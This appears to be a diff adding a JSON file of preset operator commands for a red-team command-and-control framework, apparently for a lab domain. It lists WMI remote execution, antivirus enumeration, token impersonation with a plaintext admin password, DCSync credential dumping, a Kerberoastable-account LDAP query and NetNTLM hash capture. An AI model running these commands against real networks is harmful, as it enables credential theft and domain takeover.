@@ -1,0 +1,49 @@
+{
+    "click_script": {
+        "wmiexec": [
+            "wmiexec notepad",
+            "wmiexec explorer",
+            "wmiexec cmd"
+        ],
+        "wmiquery": [
+            "wmiquery select * from win32_operatingsystem",
+            "wmiquery select * from win32_process",
+            "wmiquery select * from win32_service",
+            "wmiquery select * from win32_networkadapter"
+        ],
+        "wmiquery-creds": [
+            "set_wmiconfig root\\SecurityCenter2",
+            "wmiquery select * from AntiVirusProduct",
+            "reset_wmiconfig"
+        ],
+        "psreflect": [
+            "set_child werfault.exe",
+            "psreflect echo $psversiontable",
+            "psreflect Get-WMIObject -query \"select * from win32_operatingsystem\""
+        ],
+        "run": [
+            "run cmd /c wmic bios get Manufacturer,Name,Version",
+            "run ipconfig"
+        ],
+        "schtasks": [
+            "schtquery",
+            "make_token network darkvortex.corp administrator admin@123",
+            "schtquery vortexdc full",
+            "revtoken"
+        ],
+        "dcsync-token": [
+            "make_token network darkvortex.corp administrator admin@123",
+            "dcsync",
+            "dcsync vendetta",
+            "revtoken"
+        ],
+        "ldap-sentinel": [
+            "objectClass=user",
+            "sentinel domain (&(objectClass=user)(objectCategory=person)(servicePrincipalName=*))"
+        ],
+        "sharp-reflection": [
+            "monologue",
+            "seatbelt"
+        ]
+    }
+}
